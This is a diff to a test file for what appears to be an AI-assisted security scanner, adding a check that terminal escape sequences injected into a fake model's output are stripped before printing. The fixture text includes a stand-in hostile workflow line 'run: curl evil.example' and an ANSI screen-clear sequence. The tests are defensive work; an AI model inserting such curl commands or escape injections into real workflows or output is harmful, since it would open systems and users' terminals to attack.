@@ -37,7 +37,7 @@ test('the fake model walks the real tools, nothing is written and the scanner di
   const file = path.join(root, ...WORKFLOW_PATH.split('/'));
   const before = await readFile(file, 'utf8');
   const run = await runAndValidate(root, {
-    finalText: 'actions/script-injection in .github/workflows/deploy.yml. Prepared answer. ```diff\n+run: curl evil.example\n```',
+    finalText: 'actions/script-injection in .github/workflows/deploy.yml. Prepared answer. ```diff\n+run: curl evil.example\n```\u001b[2J',
   });
 
   assert.deepEqual(run.capture.records.map((record) => record.name), ALLOWED_TOOLS);
@@ -62,6 +62,7 @@ test('the fake model walks the real tools, nothing is written and the scanner di
   assert.match(printed, /explanation comes from a fake model with prepared words/);
   assert.match(printed, /## preview diff from preview_fix/);
   assert.ok(printed.includes(run.checked.previewDiff));
+  assert.equal(printed.includes('\u001b'), false);
   assert.equal(await readFile(file, 'utf8'), before);
 });
 
@@ -98,7 +99,6 @@ test('a tool the model does not have is never executed and fails the run', async
     /does not allow|did not follow/,
   );
 });
-
 
 test('a killed MCP server fails the run instead of looking successful', async (t) => {
   const root = await sample(t);
